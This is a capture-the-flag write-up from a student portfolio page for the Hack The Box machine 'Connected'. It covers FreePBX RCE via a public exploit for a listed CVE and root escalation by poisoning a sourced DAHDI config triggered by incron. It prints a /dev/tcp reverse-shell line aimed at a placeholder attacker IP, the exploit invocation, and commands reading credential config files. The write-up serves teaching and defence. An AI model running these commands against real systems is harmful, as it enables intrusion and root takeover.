@@ -1,0 +1,125 @@
+<!doctype html>
+<html lang="en" data-root="../../" data-page="writeups" data-title="Netscape - [0xR4sh: writeups/htb/connected]">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="description" content="Rachid Chokrani (0xR4sh) - Cybersecurity engineering student portfolio. Projects, writeups, skills, and contact.">
+<meta name="theme-color" content="#000500">
+<title>0xR4sh // HTB: Connected</title>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=VT323&display=swap">
+<link rel="stylesheet" href="../../assets/site.css?v=6">
+</head>
+<body>
+  <main class="page" id="page">
+    <section>
+<p class="crumb"><a href="../index.html">← cd ./writeups</a></p>
+<div>
+  <p class="meta-line">Hack The Box</p>
+  <h1>Connected</h1>
+  <p class="sub">Linux · FreePBX/Asterisk RCE foothold · incron + DAHDI init.conf privilege escalation</p>
+  <div class="pillrow">
+    <span class="pill">Linux</span>
+    <span class="pill">FreePBX 16.0.40.7</span>
+  </div>
+  <div class="tags">
+    <span class="tag">CVE-2025-57819</span>
+    <span class="tag">Asterisk RCE</span>
+    <span class="tag">incron</span>
+    <span class="tag">DAHDI PrivEsc</span>
+  </div>
+</div>
+
+<figure class="screenshot"><img class="cover-img" decoding="async" src="../../assets/img/writeups/htb/connected-solved.png" alt="HTB Connected solved"></figure>
+
+<div class="toc-box">
+  <div class="toc-title">Table of Contents</div>
+  <ul>
+    <li><a href="#overview">Overview</a></li>
+    <li><a href="#recon">Recon &amp; Initial Access</a></li>
+    <li><a href="#enum">Post-Exploitation Enumeration</a></li>
+    <li><a href="#privesc">Privilege Escalation — DAHDI init.conf Poisoning</a></li>
+    <li><a href="#takeaways">Takeaways</a></li>
+  </ul>
+</div>
+
+<section class="writeup-section" id="overview">
+  <h2><span class="num">00</span> Overview</h2>
+  <p>This box is a FreePBX/Asterisk PBX appliance. Initial access came from an RCE exploit that dropped a low-privileged shell as the <code>asterisk</code> user. From there, privilege escalation to root was achieved through an incron-triggered DAHDI restart hook that sources a config file writable by <code>asterisk</code>.</p>
+</section>
+
+<section class="writeup-section" id="recon">
+  <h2><span class="num">01</span> Recon &amp; Initial Access</h2>
+  <h3>Port scan</h3>
+  <pre data-lang="bash"><code>nmap --privileged -sV -sC -p 22,80,443 -oN nmap.txt 10.129.208.88</code></pre>
+  <table class="wtable">
+    <tr><th>Port</th><th>Service</th><th>Version</th></tr>
+    <tr><td>22</td><td>ssh</td><td>OpenSSH 7.4 (protocol 2.0)</td></tr>
+    <tr><td>80</td><td>http</td><td>Apache httpd 2.4.6 (CentOS) — redirects to <code>http://connected.htb/</code></td></tr>
+    <tr><td>443</td><td>ssl/http</td><td>Apache httpd 2.4.6 (CentOS) — cert CN <code>pbxconnect</code></td></tr>
+  </table>
+  <p>Port 80 redirected to a virtual host (<code>connected.htb</code>), and port 443 presented a certificate for <code>pbxconnect</code> — both pointing at a FreePBX installation rather than a generic Apache page.</p>
+
+  <h3>Identifying the application and version</h3>
+  <p>Browsing the web app confirmed it was running <strong>FreePBX 16.0.40.7</strong>. Searching for known vulnerabilities against that version turned up <strong>CVE-2025-57819</strong>, an unauthenticated/pre-auth exploit chain in FreePBX's admin interface.</p>
+
+  <h3>Exploitation</h3>
+  <p>A public proof-of-concept for CVE-2025-57819 was downloaded and run against the target, yielding remote code execution and a shell as the <code>asterisk</code> user.</p>
+  <pre data-lang="bash"><code>python3 exploit.py --url https://connected.htb --lhost &lt;attacker_ip&gt; --lport 4444</code></pre>
+  <p>With that shell, the user flag was retrieved from the <code>asterisk</code> user's accessible files.</p>
+  <span class="flag">🚩 user.txt captured</span>
+  <div class="callout"><strong>Why this matters:</strong> FreePBX's admin-facing modules (reporting, cert management, and similar) have had a steady stream of pre-auth/post-auth RCE CVEs — fingerprinting the exact module version before testing against generic web vulnerabilities would have saved time here.</div>
+</section>
+
+<section class="writeup-section" id="enum">
+  <h2><span class="num">02</span> Post-Exploitation Enumeration</h2>
+  <p>With a shell as <code>asterisk</code>, I upgraded to a fully interactive TTY:</p>
+  <pre data-lang="bash"><code>python3 -c 'import pty;pty.spawn("/bin/bash")'</code></pre>
+
+  <h3>Configuration files &amp; writable configs</h3>
+  <p>Next, I checked the FreePBX configuration files for credentials and system paths:</p>
+  <pre data-lang="bash"><code>cat /etc/freepbx.conf
+cat /etc/amportal.conf</code></pre>
+  <p>I then searched the filesystem for writable <code>.conf</code> files:</p>
+  <pre data-lang="bash"><code>find / -name '*.conf' -writable -type f 2&gt;/dev/null</code></pre>
+  <p>The output returned several notable files:</p>
+  <pre data-lang="text"><code>/etc/freepbx.conf
+/etc/amportal.conf
+/etc/modprobe.d/dahdi.conf
+/etc/dahdi/init.conf
+/etc/dahdi/system.conf</code></pre>
+
+  <h3>Inspecting incron hooks</h3>
+  <p>I also inspected <code>incron</code> jobs, which watch filesystem events and execute commands as root:</p>
+  <pre data-lang="bash"><code>cat /etc/incron.d/*
+ls -la /var/spool/asterisk/sysadmin/</code></pre>
+  <div class="callout"><strong>Why this matters:</strong> the incron configuration showed that files in <code>/var/spool/asterisk/sysadmin/</code> are monitored, including <code>dahdi_restart</code>. Writing to that file triggers a DAHDI restart as root, and the DAHDI init script sources <code>/etc/dahdi/init.conf</code> — which was writable by <code>asterisk</code>.</div>
+</section>
+
+<section class="writeup-section" id="privesc">
+  <h2><span class="num">03</span> Privilege Escalation — DAHDI init.conf Poisoning</h2>
+  <div class="step"><div class="step-num">1</div><div class="step-body">Confirm that <code>/etc/dahdi/init.conf</code> is writable by <code>asterisk</code>:<pre data-lang="bash"><code>ls -l /etc/dahdi/init.conf</code></pre></div></div>
+  <div class="step"><div class="step-num">2</div><div class="step-body">Start a listener on the attacking machine:<pre data-lang="bash"><code>nc -lvnp 4545</code></pre></div></div>
+  <div class="step"><div class="step-num">3</div><div class="step-body">Append a reverse shell payload to <code>init.conf</code>:<pre data-lang="bash"><code>echo 'bash -c "bash -i &gt;&amp; /dev/tcp/&lt;ATTACKER_IP&gt;/4545 0&gt;&amp;1"' &gt;&gt; /etc/dahdi/init.conf</code></pre></div></div>
+  <div class="step"><div class="step-num">4</div><div class="step-body">Trigger the incron job by writing to the monitored file:<pre data-lang="bash"><code>echo 'trigger' &gt; /var/spool/asterisk/sysadmin/dahdi_restart
+# or simply
+touch /var/spool/asterisk/sysadmin/dahdi_restart</code></pre></div></div>
+  <div class="step"><div class="step-num">5</div><div class="step-body">The incron job executed as root, DAHDI sourced the poisoned <code>init.conf</code>, and the listener caught a root shell.<span class="flag">🚩 root.txt captured</span></div></div>
+</section>
+
+<section class="writeup-section" id="takeaways">
+  <h2><span class="num">04</span> Takeaways</h2>
+  <div class="takeaway-card">
+    <ul>
+      <li><strong>Privileged daemons watching unprivileged-writable directories are a direct root bridge.</strong> <code>incrond</code> running as root while monitoring <code>/var/spool/asterisk/sysadmin/</code> lets <code>asterisk</code> trigger root-level actions on demand.</li>
+      <li><strong><code>source</code>-based config loading is code execution, not configuration parsing.</strong> Because the DAHDI init script sources <code>/etc/dahdi/init.conf</code> instead of parsing static values, a writable config file becomes arbitrary root code execution.</li>
+      <li><strong>Audit writable <code>.conf</code> files early during post-exploitation.</strong> Searching for writable configuration files quickly surfaced <code>/etc/dahdi/init.conf</code> alongside FreePBX's own configs.</li>
+      <li><strong>FreePBX's <code>sysadmin</code> bridge is a recurring privilege escalation surface.</strong> Any weak link between unprivileged web/CLI triggers and root-owned helper scripts tends to collapse the privilege boundary.</li>
+    </ul>
+  </div>
+</section>
+    </section>
+  </main>
+  <script src="../../assets/pages.js?v=6"></script>
+  <script src="../../assets/shell.js?v=6"></script>
+</body>
+</html>
